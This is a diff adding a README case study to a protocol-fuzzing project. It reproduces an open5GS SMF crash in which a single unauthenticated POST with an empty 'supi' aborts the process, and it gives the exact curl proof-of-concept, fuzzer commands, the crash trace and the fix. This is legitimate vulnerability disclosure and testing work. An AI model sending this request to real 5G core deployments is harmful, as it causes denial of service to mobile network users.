@@ -130,3 +130,81 @@ sudo scripts/open5gs.sh setup v2.7.7          # build (ASAN by default)
 sudo scripts/open5gs.sh start v2.7.7          # run all NFs
 #   add --gcov for a coverage build, --no-asan for a plain build
 ```
+
+## Case study: reproducing an SMF crash ([open5gs#4532](https://github.com/open5gs/open5gs/issues/4532))
+
+NetworkFuzzer's SBI fuzzer found an **unauthenticated remote DoS in the open5GS
+SMF**: a single `POST /nsmf-pdusession/v1/sm-contexts` with an **empty `supi`**
+aborts the process at `ogs_assert(klen)` (`lib/core/ogs-hash.c:316`), because
+`strlen("") == 0` is passed as a hash-key length. Affected **v2.7.7**
+(CVSS 3.1 **8.6 High**); fixed on `main`. Full walk-through below.
+
+### 1. Install and run the buggy version (v2.7.7)
+
+```bash
+sudo scripts/open5gs.sh setup v2.7.7     # clone + checkout v2.7.7 + build
+sudo scripts/open5gs.sh start v2.7.7     # start all NFs (NRF, SMF, …)
+```
+
+The SMF SBI interface comes up on `127.0.0.4:7777`.
+
+### 2. Reproduce deterministically (one request)
+
+```bash
+curl --http2-prior-knowledge \
+  -X POST http://127.0.0.4:7777/nsmf-pdusession/v1/sm-contexts \
+  -H "Content-Type: application/json" \
+  -d '{
+    "supi": "",
+    "pduSessionId": 1,
+    "dnn": "internet",
+    "sNssai": {"sst": 1, "sd": "010203"},
+    "servingNfId": "11111111-1111-1111-1111-111111111111",
+    "guami": {"plmnId": {"mcc": "001", "mnc": "01"}, "amfId": "020040"},
+    "servingNetwork": {"mcc": "001", "mnc": "01"},
+    "requestType": "INITIAL_REQUEST",
+    "anType": "3GPP_ACCESS",
+    "ratType": "NR",
+    "smContextStatusUri": "http://127.0.0.5:7777/namf-callback/v1/x/sm-context-status/1"
+  }'
+# The SMF aborts immediately; curl then hangs (no response) — the NF is down.
+```
+
+### 3. Or let the fuzzer find it
+
+The RL SBI fuzzer mutates the `sm-contexts` create request (including empty /
+boundary `supi` values) and classifies the resulting process death as a crash.
+The triggering request and the full PDU history are saved for replay.
+
+```bash
+python fuzzer/rl/train_protocol.py --protocol sbi --nf-type SMF \
+    --target-host 127.0.0.4 --target-port 7777 --timesteps 20000
+
+# Replay a saved crash corpus against a fresh SMF to confirm reproduction:
+python fuzzer/rl/replay_crash.py fuzzer/data/crashes/<crash>.json
+```
+
+Tip: the default ASAN build gives a sanitizer-backed trace; add `--gcov` to the
+setup/start to watch which SMF source lines the fuzzer reached on the dashboard.
+
+### 4. Crash trace
+
+![SMF crash trace (open5gs#4532)](docs/assets/smf-crash-4532.svg)
+
+```text
+12/29 14:23:18.513: [core] FATAL: ogs_hash_get_debug: Assertion `klen' failed. (../lib/core/ogs-hash.c:316)
+12/29 14:23:18.562: [core] FATAL: backtrace() returned 10 addresses (../lib/core/ogs-abort.c:37)
+    libogscore.so.2(ogs_hash_get_debug+0x183)
+    open5gs-smfd(+0xfaeab)      # smf_ue_find_by_supi / smf_sess_add_by_sm_context
+    open5gs-smfd(+0x102068)     # nsmf-pdusession sm-contexts create handler
+    libogscore.so.2(ogs_fsm_dispatch+0x1ad)
+```
+
+### 5. Root cause and fix
+
+`smf_ue_find_by_supi()` looks the UE up in a hash keyed by the SUPI string; an
+empty SUPI gives `klen = 0`, tripping `ogs_assert(klen)`. The fix (on `main`)
+rejects empty SUPI at the SMF entry points (the same guard the AUSF already had
+in PR #3742) and validates `pduSessionId` via `ogs_pdu_session_id_is_valid()`
+before the lookup. The same pattern affects `amf_ue_find_by_supi()` and
+`udm_ue_find_by_supi()`.
